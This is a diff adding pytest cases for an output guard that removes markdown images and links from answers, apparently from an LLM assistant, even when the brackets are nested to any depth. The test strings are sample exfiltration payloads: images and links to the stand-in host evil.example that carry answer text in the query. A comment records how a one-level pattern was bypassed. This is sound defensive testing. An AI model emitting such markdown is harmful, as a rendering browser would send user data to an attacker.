@@ -136,6 +136,26 @@ def test_guard_removes_reference_and_nested_images_even_to_allowed_domains(image
     assert cleaned.startswith("Leave is 18 days.")
 
 
+@pytest.mark.parametrize("answer", [
+    "Leave is 18 days. ![a [b [c]] d](//evil.example/p.png?q=leave)",
+    "Leave is 18 days. ![[[[x]]]](https://intranet.harbourline.example/p.png?q=leave)",
+    "Leave is 18 days. [the [leave] policy](//evil.example/x?q=leave)",
+    "Leave is 18 days. [a [b](//evil.example/x?q=leave) c](https://intranet.harbourline.example/leave)",
+])
+def test_guard_counts_brackets_to_any_depth(answer):
+    # CommonMark allows balanced brackets in link text to any depth. A pattern that matched one level
+    # left "![a [b [c]] d](//evil.example/...)" in the answer, and the browser fetched it.
+    cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+    assert "evil.example" not in cleaned and "![" not in cleaned
+    assert cleaned.startswith("Leave is 18 days.") and len(removed) == 1
+
+
+def test_guard_leaves_escaped_brackets_and_unclosed_ones_alone():
+    answer = "Leave is 18 days \\[1](not a link) [[[ and ] ( )."
+    cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
+    assert cleaned == answer and removed == []
+
+
 def test_guard_leaves_an_exclamation_before_a_citation_alone():
     answer = "Leave is 18 days![1] See [the policy][p].\n\n[p]: https://intranet.harbourline.example/leave"
     cleaned, removed = guard_answer(answer, allowed_domains=["harbourline.example"])
